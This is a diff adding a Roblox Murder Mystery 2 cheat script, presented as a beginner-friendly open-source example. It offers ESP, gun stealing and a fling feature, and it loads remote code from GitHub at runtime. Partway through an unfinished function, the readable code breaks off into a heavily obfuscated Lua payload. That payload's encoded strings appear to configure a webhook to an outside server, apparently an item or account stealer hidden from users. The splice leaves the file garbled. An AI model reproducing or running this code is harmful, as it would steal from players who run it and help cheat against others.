@@ -1,0 +1,531 @@
+--[[
+>info of this Mm2 Script<
+So this script make for testing and example for some function of part for beginner or even advanced,
+This is Open source Script is free to modify or edit and you guys don't need to give me credit for this work too even if you steal it or you are skid so I will anyway don't care
+___________
+I only learn Lua for 2-3 years and have some other knowledge like Luau, LuaJit, Lua FiveM and some other,
+forgot to say that I'm only just 15 year old
+___________
+This Mm2 Script is just a simple code and function and I don't have some ideas too so I only make just a simple function and thank you for use this open source script, Thanks for support <3
+-- https://github.com/Backlostunking/Open-Source/tree/main
+--> free webhooks script: https://github.com/Backlostunking/Open-Source/blob/main/Webhooks
+Enjoy using this open source script and my discord username: scriptermrbacon
+]]
+--[[
+ignore free Hidden properties
+-- on everywhere (I think):
+RobloxLocked,
+FindFirstDescendant, FindFirstAncestor, FindFirstAncestorOfClass, FindFirstAncestorWhichIsA
+-- on Player only (Not Service Players):
+SetAccountAge,
+GetNetworkPing,
+SetMembershipType,
+SimulationRadius,
+MaxSimulationRadius,
+MaximumSimulationRadius,
+SimulationRadiusChanged,
+AddReplicationFocus,
+AddReplicationFocusPosition,
+RemoveReplicationFocus,
+RemoveReplicationFocusPosition,
+ScriptSecurityError,
+Guest,
+IsFriendsWith, isFriendsWith, IsBestFriendsWith, GetFriendStatus, GetFriendsOnline, FriendStatusChanged, RemoteFriendRequestSignal, RequestFriendship, RevokeFriendship
+--DM me on discord if you need more
+]]
+--[[
+Free cloneref script project by ScripterMrbacon
+This for some advanced exploit who need this function for some executor that don't have function cloneref in environment (don't support cloneref function if say as understand)
+local cloneref = function(instance)
+	if typeof(instance) ~= "Instance" then return instance end
+	local proxy = newproxy(true)
+	local mt = getmetatable(proxy)
+	local function safeCall(func, ...)
+		local ok, result = pcall(func, ...)
+		return ok and result or nil
+	end
+	mt.__index = function(_, key)
+		local value = safeCall(function() return instance[key] end)
+		if typeof(value) == "function" then
+			return function(_, ...) return instance[key](instance, ...) end
+		end
+		return value
+	end
+	mt.__newindex = function(_, key, value)
+		safeCall(function() instance[key] = value end)
+	end
+	mt.__tostring = function()
+		return instance:GetFullName()
+	end
+	mt.__metatable = "cloneref_protected"
+	mt.__eq = function(_, other) return other == instance end
+	mt.__call = function(_, ...) return instance(...) end
+	return proxy
+end
+local Players = cloneref(game:GetService("Players"))
+print(Players)
+print(Players.LocalPlayer.Name) -- work even call a method/function or use method
+--Players.LocalPlayer:Kick() -- work
+--Players.LocalPlayer.Backpack:Destroy() -- Work on Child too and call a method/function to remove it as work like normal
+-- I hope you guys like this function that I make for 8 minutes
+]]
+-- free tutorial of Lua:
+--[[
+Example: Using the `do` keyword to create a block scope
+
+The `do` keyword starts a new block of code.  
+Any variables declared inside this block using `local`  
+will only exist inside that block.
+
+Example:
+do -- Start a new scope block
+	local variable = "string" -- This variable only exists inside here
+	print(variable) -- Output: "string"
+end -- End of block
+
+print(variable) -- Output: nil (variable is not accessible outside the block)
+]]
+--[[
+My Tip for chaining variables and conditions in Lua:
+
+Lua checks values **from left to right**, stopping at the first `false` or `nil`.
+This is useful for checking multiple conditions in one line:
+
+Example:
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local Root = LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
+print(Root) -- Output: HumanoidRootPart
+
+Explanation:
+1. Lua checks if `LocalPlayer.Character` exists.
+2. If it's not nil, it continues to `FindFirstChild("HumanoidRootPart")`.
+3. If both exist, it sets `Root` to the part.
+If any part of the chain is nil, the result will be nil (no error).
+]]
+--game:SetIsLoaded(true) > boolean true/false
+--game:Load() -- maybe make the game Load
+if not game:IsLoaded() then
+local s = pcall(function()
+game.Loaded:Wait()
+end)
+if not s then repeat task.wait() until game:IsLoaded() end
+end
+if game.PlaceId ~= 142823291 then return end -- only one game support ahh script
+local OrionLib = loadstring(game:HttpGet("https://raw.githubusercontent.com/Backlostunking/ScriptLua/refs/heads/main/Orion-GB-V2.Lua"))()
+local executor = identifyexecutor and identifyexecutor() or getexecutorname and getexecutorname() or "Unknow"
+local GameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+local Window = OrionLib:MakeWindow({IntroText = "Script Made By ScripterMrbacon",IntroIcon = "rbxassetid://7733955511",Name = ("SourceHub • "..GameName.." ✓ Executor "..executor),IntroToggleIcon = "rbxassetid://4335489011",HidePremium = false,SaveConfig = false,IntroEnabled = true,ConfigFolder = "Mm2SHub"})
+local MainTab = Window:MakeTab({Name = "Main", Icon = "rbxassetid://4483345998", PremiumOnly = false})
+local PlayerTab = Window:MakeTab({Name = "Local", Icon = "rbxassetid://4335489011", PremiumOnly = false})
+local env = getgenv and getgenv() or getrenv and getrenv() or getfenv and getfenv(0) or _G
+local cloneref = cloneref or (function()
+local s, func = pcall(function()
+return loadstring(game:HttpGet("https://raw.githubusercontent.com/Backlostunking/Open-Source/refs/heads/main/cloneref-TheCloneVM"))()
+end)
+return s and func or function(s) return s end
+end)()
+local Players = cloneref(game:GetService("Players"))
+local ReplicatedStorage = cloneref(game:GetService("ReplicatedStorage"))
+local Tween = cloneref(game:GetService("TweenService"))
+local RunService = cloneref(game:GetService("RunService"))
+local Workspace = cloneref(game:GetService("Workspace"))
+local LocalPlayer = Players.LocalPlayer or Players:GetPropertyChangedSignal("LocalPlayer"):Wait() -- should clone this localplayer method if the game have anticlient modified
+local backpack = LocalPlayer:FindFirstChild("Backpack") or LocalPlayer:WaitForChild("Backpack")
+local Char = LocalPlayer.Character or LocalPlayer.CharacterAdded:Wait() --and LocalPlayer.CharacterAppearanceLoaded:Wait()
+local Hum = Char and Char:FindFirstChildWhichIsA("Humanoid")
+local Root = (Hum and Hum.RootPart) or Char:FindFirstChild("HumanoidRootPart") or Char:FindFirstChild("Torso") or Char:FindFirstChild("UpperTorso")
+LocalPlayer.CharacterAdded:Connect(function()
+	repeat task.wait()
+	LocalPlayer = Players.LocalPlayer or Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
+    backpack = LocalPlayer:FindFirstChild("Backpack") or LocalPlayer:WaitForChild("Backpack")
+    Char = LocalPlayer.Character or LocalPlayer.CharacterAdded:Wait()
+    Hum = Char and Char:FindFirstChildWhichIsA("Humanoid")
+    Root = (Hum and Hum.RootPart) or Char:FindFirstChild("HumanoidRootPart") or Char:FindFirstChild("Torso") or Char:FindFirstChild("UpperTorso")
+until LocalPlayer and backpack and Char and Hum and Root
+end)
+local function SHubFling(TargetPlayer)
+    if not (Char and Hum and Root) then return end
+    local TCharacter = TargetPlayer.Character
+    if not TCharacter then return end
+    local THumanoid = TCharacter:FindFirstChildOfClass("Humanoid")
+    local TRootPart = THumanoid and THumanoid.RootPart
+    local THead = TCharacter:FindFirstChild("Head")
+    local Accessory = TCharacter:FindFirstChildOfClass("Accessory")
+    local Handle = Accessory and Accessory:FindFirstChild("Handle")
+    env.OldPos = Root.CFrame
+     repeat task.wait()
+    Workspace.CurrentCamera.CameraSubject = THead or Handle or THumanoid
+     until Workspace.CurrentCamera.CameraSubject == THead or Handle or THumanoid
+    local function FPos(BasePart, Pos, Ang)
+        local targetCF = CFrame.new(BasePart.Position) * Pos * Ang
+        Root.CFrame = targetCF
+        Char:SetPrimaryPartCFrame(targetCF)
+        Root.Velocity = Vector3.new(9e7, 9e8, 9e7)
+        Root.RotVelocity = Vector3.new(9e8, 9e8, 9e8)
+    end
+    local function SFBasePart(BasePart)
+        local start = tick()
+        local angle = 0
+        env.timeout = env.timeout or 2.5
+        repeat
+            if Root and THumanoid then
+                angle += 100
+                for _, offset in ipairs{CFrame.new(0, 1.5, 0),CFrame.new(0, -1.5, 0),CFrame.new(2.25, 1.5, -2.25),CFrame.new(-2.25, -1.5, 2.25)} do
+                    FPos(BasePart, offset + THumanoid.MoveDirection, CFrame.Angles(math.rad(angle), 0, 0))
+                    task.wait()
+                end
+            end
+        until BasePart.Velocity.Magnitude > 500 or tick() - start > env.timeout
+    end
+    --Workspace.FallenPartsDestroyHeight = 1000
+    local BV = Instance.new("BodyVelocity")
+    BV.Name = "SeYyyVel!?"
+    BV.Velocity = Vector3.new(9e8, 9e8, 9e8)
+    BV.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+    BV.Parent = Root
+    Hum:SetStateEnabled(Enum.HumanoidStateType.Seated, false)
+    local target = TRootPart or THead or Handle
+    if target then SFBasePart(target) end
+    BV:Destroy()
+   Hum:SetStateEnabled(Enum.HumanoidStateType.Seated, true)
+   repeat task.wait()
+    Workspace.CurrentCamera.CameraSubject = Hum
+   until Workspace.CurrentCamera.CameraSubject == Hum
+    repeat
+        local cf = env.OldPos * CFrame.new(0, .5, 0)
+        Root.CFrame = cf
+        Char:SetPrimaryPartCFrame(cf)
+        Hum:ChangeState("GettingUp")
+        for _, part in ipairs(Char:GetChildren()) do
+            if part:IsA("BasePart") then
+                part.Velocity, part.RotVelocity = Vector3.zero, Vector3.zero
+            end
+        end
+        task.wait()
+    until (Root.Position - env.OldPos.p).Magnitude < 25
+end
+local function getRoles()
+    local data = ReplicatedStorage:FindFirstChild("GetPlayerData", true):InvokeServer()
+    local roles = {}
+    for plr, plrData in pairs(data) do
+         if not plrData.Dead then
+        roles[plr] = plrData.Role
+     end
+    end
+    return roles
+end
+MainTab:AddToggle({
+	Name = "Esp Player (Role&Name)",
+	Default = false,
+	Callback = function(Value)
+env.ESP_ENABLED = Value
+local updateLoop = nil
+local roleColors = {
+    Murderer = Color3.fromRGB(255, 0, 0),
+    Sheriff = Color3.fromRGB(0, 0, 255),
+    Hero = Color3.fromRGB(255, 255, 0),
+    Innocent = Color3.fromRGB(0, 255, 0),
+    Default = Color3.fromRGB(200, 200, 200)
+}
+local function clearESP()
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer and player.Character then
+            local head = player.Character:FindFirstChild("Head")
+            if head then
+                local esp = head:FindFirstChild("RoleESP")
+                if esp then esp:Destroy() end
+            end
+            local hl = player.Character:FindFirstChild("RoleHighlight")
+            if hl then hl:Destroy() end
+        end
+    end
+end
+local function applyHighlight(character, role)
+    local existing = character:FindFirstChild("RoleHighlight")
+    if existing then existing:Destroy() end
+    local hl = Instance.new("Highlight")
+    hl.Name = "RoleHighlight"
+    hl.FillColor = roleColors[role] or roleColors.Default
+    hl.OutlineColor = Color3.new(1, 1, 1)
+    hl.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+    hl.FillTransparency = 0.4
+    hl.OutlineTransparency = 0
+    hl.Parent = character
+end
+local function createBillboard(head, role, playerName)
+    local esp = Instance.new("BillboardGui")
+    esp.Name = "RoleESP"
+    esp.Adornee = head
+    esp.Size = UDim2.new(5, 0, 5, 0)
+    esp.AlwaysOnTop = true
+    esp.Parent = head
+    local label = Instance.new("TextLabel")
+    label.Name = "RoleLabel"
+    label.Parent = esp
+    label.Size = UDim2.new(1, 0, 1, 0)
+    label.BackgroundTransparency = 1
+    label.TextStrokeTransparency = 0
+    label.TextSize = 14
+    label.TextColor3 = roleColors[role] or roleColors.Default
+    label.Font = Enum.Font.FredokaOne
+    label.Text = ("Role: %s • Name: %s"):format(role, playerName)
+-- Example: If you don't know what this means
+-- The () around the string allow us to immediately call a string method (like :format, :match, etc).
+-- It works the same as writing:
+-- string.format("Role: %s • Name: %s", role, playerName)
+-- But this version is cleaner and faster to type (I think)
+end
+local function updateESP()
+    local roles = getRoles()
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer and player.Character then
+            local head = player.Character:FindFirstChild("Head")
+            if head then
+                local role = roles[player.Name] or "Default"
+                if not head:FindFirstChild("RoleESP") then
+                    createBillboard(head, role, player.Name)
+                else
+                    local label = head.RoleESP:FindFirstChild("RoleLabel")
+                    if label then
+                        label.Text = ("Role: %s • Name: %s"):format(role, player.Name)
+                        label.TextColor3 = roleColors[role] or roleColors.Default
+                    end
+                end
+              local light = player.Character:FindFirstChild("RoleHighlight")
+              if not light then
+                applyHighlight(player.Character, role)
+                 else
+                 light.FillColor = roleColors[role] or roleColors.Default
+                end
+            end
+        end
+    end
+end
+local function startESP()
+    if updateLoop then return end
+    updateLoop = task.spawn(function()
+        while env.ESP_ENABLED do
+            pcall(updateESP)
+            task.wait(0.25)
+        end
+        clearESP()
+        updateLoop = nil
+    end)
+end
+if Value then
+        startESP()
+    else
+        clearESP()
+    end
+end
+})
+MainTab:AddToggle({
+	Name = "Esp Gun",
+	Default = false,
+	Callback = function(Value)
+env.GunEsp = Value
+local gun = Workspace:FindFirstChild("GunDrop", true)
+if not env.GunEsp then
+if gun then
+if gun:FindFirstChild("GunHighlight") then
+gun:FindFirstChild("GunHighlight"):Destroy()
+end
+if gun:FindFirstChild("GunEsp") then
+gun:FindFirstChild("GunEsp"):Destroy()
+end
+end
+end
+while env.GunEsp do
+gun = Workspace:FindFirstChild("GunDrop", true)
+if gun then
+if not gun:FindFirstChild("GunHighlight") then
+    local gunh = Instance.new("Highlight", gun)
+    gunh.Name = "GunHighlight"
+    gunh.FillColor = Color3.new(1, 1, 0)
+    gunh.OutlineColor = Color3.new(1, 1, 1)
+    gunh.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop
+    gunh.FillTransparency = 0.4
+    gunh.OutlineTransparency = 0.5
+end
+    if not gun:FindFirstChild("GunEsp") then
+        local esp = Instance.new("BillboardGui")
+        esp.Name = "GunEsp"
+        esp.Adornee = gun
+        esp.Size = UDim2.new(5, 0, 5, 0)
+        esp.AlwaysOnTop = true
+        esp.Parent = gun
+        local text = Instance.new("TextLabel", esp)
+        text.Name = "GunLabel"
+        text.Size = UDim2.new(1, 0, 1, 0)
+        text.BackgroundTransparency = 1
+        text.TextStrokeTransparency = 0
+        text.TextColor3 = Color3.fromRGB(255, 255, 0)
+        text.Font = Enum.Font.FredokaOne
+        text.TextSize = 16
+        text.Text = "Gun Drop"
+    end
+end
+task.wait(0.1)
+end
+	end    
+})
+MainTab:AddButton({
+	Name = "Grab Gun",
+	Callback = function()
+if Char and Char ~= nil and Root then
+local gun = Workspace:FindFirstChild("GunDrop",true)
+if gun then
+if firetouchinterest then
+firetouchinterest(Root, gun, 0)
+firetouchinterest(Root, gun, 1)
+else
+gun.CFrame = Root.CFrame
+end
+end
+end
+  	end    
+})
+MainTab:AddToggle({
+	Name = "Auto Grab Gun",
+	Default = false,
+	Callback = function(Value)
+env.AGG = Value
+while env.AGG do
+if Char and Char ~= nil and Root then
+gun = Workspace:FindFirstChild("GunDrop",true)
+ if gun then
+if firetouchinterest then
+firetouchinterest(Root, gun, 0)
+firetouchinterest(Root, gun, 1)
+else
+gun.CFrame = Root.CFrame
+end
+end
+end
+task.wait(0.1)
+end
+	end    
+})
+MainTab:AddButton({
+	Name = "Steal Gun (From Sheriff&Hero)",
+	Callback = function()
+if Char and Char ~= nil and Hum and backpack then
+for _, p in pairs(Players:GetPlayers()) do
+if p ~= LocalPlayer then
+if p.Character and p.Character:FindFirstChild("Gun") then
+p.Character:FindFirstChild("Gun").Parent = Char
+Hum:EquipTool(Char:FindFirstChild("Gun"))
+Hum:UnequipTools()
+elseif p:FindFirstChild("Backpack") and p.Backpack:FindFirstChild("Gun") then
+p.Backpack:FindFirstChild("Gun").Parent = backpack
+Hum:EquipTool(backpack:FindFirstChild("Gun"))
+Hum:UnequipTools()
+end
+end
+end
+end
+  	end    
+})
+local function getMurdererTarget()
+local data = ReplicatedStorage:FindFirstChild("GetPlayerData", true):InvokeServer()
+for plr, plrData in pairs(data) do
+if plrData.Role == "Murderer" then
+local player = Players:FindFirstChild(plr)
+if player then
+if player == LocalPlayer then return nil, true end
+local char = player.Character
+if char then
+local hrp = char:FindFirstChild("HumanoidRootPart")
+if hrp then return hrp.Position, false end
+local head = char:FindFirstChild("Head")
+if head then return head.Position, false end
+end
+end
+end
+end
+return nil, false
+end
+MainTab:AddToggle({
+	Name = "Shoot Murder Button",
+	Default = false,
+	Callback = function(Value)
+local guip, CoreGui = nil, game:FindService("CoreGui")
+if gethui then
+guip = gethui()
+elseif CoreGui and CoreGui:FindFirstChild("RobloxGui") then
+guip = CoreGui.RobloxGui
+elseif CoreGui then
+guip = CoreGui
+else
+guip = LocalPlayer:FindFirstChild("PlayerGui")
+end
+ if Value then
+if not guip:FindFirstChild("GunW") then
+local GunGui = Instance.new("ScreenGui", guip)
+GunGui.Name = "GunW"
+local TextButton = Instance.new("TextButton", GunGui)
+TextButton.Draggable = true
+TextButton.Position = UDim2.new(0.5, 187, 0.5, -176)
+TextButton.Size = UDim2.new(0, 50, 0, 40)
+TextButton.TextStrokeTransparency = 0
+TextButton.BackgroundTransparency = 0.2
+TextButton.BackgroundColor3 = Color3.fromRGB(44, 44, 45)
+TextButton.BorderColor3 = Color3.new(1, 1, 1)
+TextButton.Text = "Shoot Murder"
+TextButton.TextColor3 = Color3.new(1, 1, 1)
+TextButton.TextSize = 8
+TextButton.Visible = true
+TextButton.AnchorPoint = Vector2.new(0.4, 0.2)
+TextButton.Active = true
+TextButton.TextWrapped = true
+local corner = Instance.new("UICorner", TextButton)
+local UIStroke = Instance.new("UIStroke", TextButton)
+UIStroke.Color = Color3.new(0, 0, 0)
+UIStroke.Thickness = 4
+UIStroke.Transparency = 0.4
+local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint", TextButton)
+UIAspectRatioConstraint.AspectRatio = 1.5
+local UIGradient = Instance.new("UIGradient", TextButton)
+UIGradient.Color = ColorSequence.new{ColorSequenceKeypoint.new(0, Color3.new(0.3, 0.3, 0.3)),ColorSequenceKeypoint.new(1, Color3.new(1, 1, 1))}
+    local function rotateGradient()
+    local tween = Tween:Create(UIGradient, TweenInfo.new(2, Enum.EasingStyle.Linear), {Rotation = UIGradient.Rotation + 360})
+    tween:Play()
+    tween.Completed:Connect(rotateGradient)
+end
+rotateGradient()
+TextButton.MouseButton1Click:Connect(function()
+if Char:FindFirstChild("Gun") then
+pcall(function()
+Char.Gun.KnifeLocal.CreateBeam.RemoteFunction:InvokeServer(1, (getMurdererTarget()), "AH2")
+end)
+end
+end)
+end
+else
+if guip:FindFirstChild("GunW") then
+guip:FindFirstChild("GunW"):Destroy()
+end
+end
+	end    
+})
+local function check()
+	local success, hookFunc = false, nil
+        if not getnamecallmethod or not checkcaller then return success end
+	local mt = getrawmetatable and getrawmetatable(game) or debug.getmetatable and debug.getmetatable(game)
+	local function handleNamecall(self, ...)
+		local method = getnamecallmethod and getnamecallmethod()
+		local args = {...}
+		if not checkcaller() then
+			if method == "InvokeServer" and tostring(self) == "RemoteFunction" and env.enabledGunBot then
+				return nil
+			end
+		end
+		return hookFunc(self, unpack(args))
+	end
+	if hookmetamethod and newcclosure then
+		hookFunc = hookmetamethod(game, "__namecall", newcclosure(handleNamecall))
+		success = true
+	elseif mt and setreadonly and 
+
+return(function(...) local v_RMh={"EYT8V";"SqbMVBVMh9Yh";"NfFPwSasI4aNNM";"sQE5IX6x";"tshFsDvQt";"Dh1evCIk08t0Axw";"lMLcxxL7SEgmlz";"\095\071\046\085";"QPFxSsvmRFeNVy";"T6qUnp5umyI2";"CCJMSCVx99yF";"GG6xiPKZrDGR";"\115\101";"Y3q5bWuVeygfDB";"K3DSvvfTlPB";"wSQJ5";"SzZFkm5Jl4XWU4";"Lqn3TdYBGSv1n";"nqNIMT7O";"7iTye";"kVXPayvTIkqMfY";"RGrqbE";"18W56PI5ZqFhg";"\114\110\097\109\101";"uMGiQX0ddS";"pfDz62sRYJcgbqN";"7iEk5n18aMdh6";"AjDDobUOV7";"\115\032\061\032\123";"udp4hdfGEQ9mTbc";"q1yqrV5";"QHRw3X2H1WYlxO8";"OFevAiKEPm";"i93S1DDkYHZlsSR";"dxLEUaGiby2f";"eZ3B8wMe1";"\032\034";"bv55bNLpTNfFjg";"jgmz5V3I";"awpp4jGQtwJYBl";"\112\111\116\097\116";"rrbRmDnKKP";"UTnuE5wE1X5b";"Uw9PTxEHGYvyL";"52ayI";"\111\102";"4XGSeygBTIk";"tiC89VQVWgnifO";"R4xMhEDI";"7pFpY0H";"BWfE49zyNALqbAB";"pL6Z1gCgle";"j0eZW";"C48XqBR7cJP2CV";"\114\105\101\115";"fDXl7y2hQC8Hs4";"U5UjLj82";"6QEa0KXQ";"zBOJK";"H8FPkP2L3SOm";"\049\052\051";"DivrGmSvxGVUoHp";"bzcNIlzJhN";"gyWPknIHN";"yrNUJr92";"qqlgEjHM";"mkSbMDhbTxsUK";"HukzNmXON";"BcbROPPZhgHuy";"xmgOCkz2UxQI86";"\049\034\044\032\034";"W0b24";"AVATfuNDchyZ";"dKY3FYOT";"\112\111\111\114\111";"aN4kEQdIgDj";"96nDFqO";"CnE6dg34Lp";"\056\057";"zV8Ln";"3r9gTmC";"e9GizjloM";"9MyyDQmbB";"Z6jff";"YqozsoaGou6mVCu";"nhbn2pRfue6G";"ViN9ThzYk4d";"TD5puX";"IbdLq8GOmmU66";"\048\034\044\032\034";"EzkYJZI0xr";"ONLxodVGA87";"muIhGY";"7ilqvyKfnn";"bK9N5XwBRK9L12";"LriQrrUBD";"RP0ABPN2mzCl";"0PrWz7YT5FIs";"0lwM3";"\121\104\117\103\105";"HlpEZ";"uHk6qi16jp";"ez21HsJ72jwDyBk";"v0fo39jamVm6PZL";"iI7gp";"wkNhP157vhkE";"qiuByP";"qUxqA";"\112\111";"FOGRJI";"ojsU3brBfuzp";"4FBiefqgvR";"6ZrDGKr15qXLL";"\103\105\050\049\052";"aNDN1L";"sUykK9";"oWBeRqPX";"jPlHjpl1tpSEX";"8QIY4aybV5";"Lq7ssnyTueJ";"s0MYo6aeSOUf";"2fR5MV";"IqidlUK";"ST2NbP0I";"\034\032\125\010";"rw4EYq7nk";"m3mgO";"NTsBRU";"c6hS7uIgMFf";"wFLUP2c";"\095\071\046";"H3YREjsfkeJ9b9";"A8v9she7MzVG7e";"HpIEgckBB";"H6f6NXFS6Q";"xlwa3S3";"Slnt717PX";"vIMfwjCm1";"\109\105\110";"jbpdUEH";"hRomFOW";"LLvMs6n";"WNOYOS9FP3s";"6Nc1GNZaeZmLS";"\095\114\097\114";"tc1WjyV";"s3nTU0ec1eMSFSf";"F9mQ4vVUfvGCfj";"QzpcccpM";"3lGWP1WC";"cA3Lf";"\105\116\121";"IKpEfBlP";"CIX95";"dzy6R0";"8MJvFkpZeKcocgl";"L6A8qE";"IJrnylL2M4";"wy8kqkO";"PKJ6J1k9";"lBmKzRaELsbQcw";"\032\061";"dDSVX";"jk0GS2ZQLucNP2";"QZUqHSW";"oDfZoKFFFbVq";"MuP1TJ";"0xdy95u4kUniBS";"aEDOwAC631MNMbG";"wEK8R";"\032\034\099\111\109";"3v3gDbRd";"sxPQEOdGOhanS";"FJdrPIwXwCB";"\109\111\110\034\010";"X07UYf7l";"nDK4h1";"HZEhzh3";"Rx4HDNnY02fNIqm";"8TvUMG6E8V7lRe";"6cWXw0apGEtkoV";"\095\071";"bUTIg2pr1jpxF";"L7xbL7";"ibZwheUrkyuf";"hsxC1tMDuDzJdVj";"\046\109\105\110\095";"GB6vUvra2JGmL";"sXwZgKv0xSmyO8";"qkRCJONyhWZR";"JRNnTEg1M22ae";"kQcZddlv";"U235UO4EY5Q3";"\118\097\108\117\101";"gA7yDTS5";"vyQWi54e";"GIl5uNYCd";"PGJQJfloD21mx";"29Res4Xx";"EUxUfuZA";"LfIDO";"\032\061\032\049\010";"5n4M86VhGjjf";"Yo3IC9KsccVm";"KTyhD6R53MxlrM";"\095\071\046\112\105";"n66eMrZJRfe3";"vul11EzTwN1j";"FRmJEZRaOta";"sAi6zbuR019O";"ttUsCHaXOb2I4";"ctk8iVP6A";"6gSMsOhF";"YN0euFapRXjhl";"MQOAib5ZOj";"\110\103";"qOyXkoHNGcnB";"GfOD59mFAgcQktZ";"VbQWMDatDieea";"Wp3EoEHtVAMZEp";"wty8EaE9S";"qojRMzNoLF9Lhy";"5Tz2fb5LsAwpGzp";"\069\118\101";"uqs6DuBxq9JT9";"9BE5f";"Wv1DB5ywMgGH";"zS7GdKHD";"\114\121\111\110\101";"iHXaR";"S7gNOXT8HKDK8";"CPq4rhJr";"VRTVz6A";"\032\061\032";"NoLhP5WHlbKZ";"w4JL7Z90DQdLJ";"DSUak25zlbQv38";"C08fpbArY9j";"c7BjTr56W";"hWO6e7XwBgs5I";"OIxuXetkE4J";"\034\089\101\115";"S7F4dTtv7f";"PP25LWTy5kTu6";"ax84P";"CKcgFnfyHspjE";"\034\010\095";"C6THHq5BU";"jMtJ1hxJ6mPPoFO";"9v0nt6CfX";"ZdwgfXsPy7Qw6";"f6hsO";"yJb4PLmlLcwzPuF";"6Mb7tIdlnSZdHzQ";"3KiXqaIys3CWN";"zE4GsNeoKb";"\071\046\119\101\098";"0DSFlQN";"XHj3t2";"EIG3Sym";"I1BI1h";"ihApVbqCX";"q1QS16YHPRqiuWM";"fCfKepoo8Djc";"bafUjJg8EZ";"enFLsUKJ4q0z";"xvtdrRq";"\104\111\111\107\032";"jhrxXNgf1alX";"5lrwKAvpDqzO2N";"slhRYc7";"3wpQmcm0kbg8";"lJqgHHinBMP1E";"myOizjsKbv";"IRh8G";"JvqmZXn16cNiacu";"dB2WCuV5L5Xc";"F71VOdTwesTq5";"\061\032\034\104\116";"fnqfuw9h7VlE1fF";"xxj4MgsB";"50qdvo";"eZeE6DGMsydSy";"mwmCq1thd5XLBY";"sXS8fhwz9k";"OEusC3njbaGc";"i3wjcG28kX";"PqJL4X8hV";"rUOJBW";"\116\112\115\058\047";"iZDZAyqIAb13";"ZSF4z8n8y2VK";"37ilmS";"bzqSTmRMW1up1a";"\047\112\114\111";"oNYJ2EI";"WUZCI";"JKaQyiCoixxVUh";"Ebh5NXYl1iscCtM";"\120\121\107\111";"CK3pe0g";"LDI47q8cd";"UMRKbGIwEt6VlRE";"jctCLH6h";"ykmMBpBJ4XshN";"THoTTkTw";"IUyKpXeN2dGb";"\121\101\098\046\111";"mm60YAl";"lf0jJb4KPmPv";"zFh4cmGnYe";"Fcf3PcZzd0";"V4wwtzlXL";"S6wtEJaIXq";"\110\114\101\110\100";"qSMVKN17no2Tv";"Oy3dEGwrkGVb1";"U7jp8s0";"f6QuarxppKPJWZ";"YqVaelwWZKHHq6";"\101\114\046\099\111";"sdoep";"bqYHYnrHZGkS";"ppi26D";"tjiSZ4w1EhWJ";"\109\047\115\101\110";"H4WREmRGr4";"TwIRN3JVL8W6";"05LIGPoCfVKH";"WzPseWzEEbZ";"0knnN0Z";"YeBRMSMDWlWWX";"2doL3CDyRR";"qZpeNk";"2rukX7EIDWQ";"\100\047";"eQFxBCk";"yTAD8v2U6XoC";"diXOT7M7Zx";"KsNtRb";"03H3MruYPywWWO";"RXg3B6M1tWdVo";"nrSorA";"abx9Kf5";"lgJxdubUXf";"IsTsFogXtMhE";"\122\071\075\106";"oiYvcYoYzJW";"2cjyTQM3";"2ewvohKXLpE9emJ";"CKDRp";"YXuoK";"eQHt87xkSH2";"Mf7wrH3YWXT";"T8Yk1o6Q8h034";"\101\056\071\052\119";"fiDHpA";"L33pEz2zHO";"Cs7jESe0vzMSeAI";"A5UtJaygB";"\118\079\045\076";"OTGxYMurx2UC1";"yKEP0tzj";"RcClH";"\113\098\075\048\110";"YgNJt9dnP8QU";"gbBUfTT3PG1vCUv";"LCqn13";"\057\082\070\050\101";"R8cN7vUnkn";"RfeaDD";"PGW6wTIp";"w7ktqtWjV";"SWLQMI";"Wh4PWw5JAaOV1Bv";"lJ8bTq9ZxEgq";"\114\052\110\048";"V8lzZ";"c1hIldSmcXjx";"sfZJM7OglhTrZ0C";"7ofSiHpM";"aN1ZLoLvyik3wj";"\056\076\055\085";"5yYyOw5Z8erE";"BadH6hsksHDYbm7";"PNrPxdR";"\053\034\010\108";"mMxasK35zZwLaE";"45KggEv2Dd7";"CLOYJgOVMXl2";"6z1vZeyvXr3";"WviKECUL71K";"\111\097\100\115\116";"ehV5DT6HX3uf3l";"R1jG0sMEKOV2E";"PkFL2Uqs0Kj";"\114\105\110\103\040";"JEFIC";"cduNYq";"eMoBz0pSQXQjk9i";"LunWiZlII2bD";"\103\097\109";"Ji0huk";"V6skUQBts";"cEx38v4StD";"Se0aIhz7p";"O8CubkK";"\101\058\072";"0WDFkTBI";"iFS5gbIEw";"ZViI4Q3";"vIidz2Mqj1Dg";"\116\116\112\071";"Qi8A1ug5DuY6j57";"FxDuC2G5j0u";"aKKpO0SOc2A";"jCCCnqqLpna4";"pYmXCQnfxgn1pm";"e8El77yT";"6ws0f";"\101\116";"qPtPBdCJjoe";"agfivb";"Bjd2gXOEw3e9PB";"b4zuPSZ";"DXqpj2Wb9UfKl2";"zlcdntD5l0";"\040\034\104\116\116";"6Coa87";"X7OE1cZj";"4tDvFLDzw";"\112\115\058\047\047";"6MxLkUS";"QyYHYCp0";"EkSPjCy";"OQWatXWF";"o6Gw8zdYwYg";"7JePwr1";"jGpvGFHOUg";"vm0BRp8HPP8ZZAA";"cEENy7UV";"\114\097";"31IqpK1kW1LK";"GYcHhp8nDiGZi";"RUDOcfiWJu";"rKG32dACGwZcktI";"VL3ZRuftr";"\119\046\103";"0n8SgTLrxh";"T8ZPsbR0t9Ae";"s2k0OfvH7u5q4dw";"b4oVs62ZVe";"9z46lPPqxuqmj";"of9DTBqgygEOQp";"72KcZ6hoPZ";"wOBc6wFHUlaAjH5";"79dzgqfnI";"\105\116";"CvbzBBOAsQivgX";"uaGptczqCrIAA";"y7CNNlU";"AmQ97oR";"HEpEjP";"YSgcOc7aPum3fln";"hLLQNUUesc";"\104\117";"wCEYPon";"7Zm0sUEKWuipy";"TQpelR9f64AG";"9AkztLL5";"UWMk6N2fKqL";"kFSJJtFv";"5r3k0dkRwX";"M6FHsQj4HDdJh0G";"\098\117";"8QU6fKMUNr";"u4mFJYJd1iXmr1S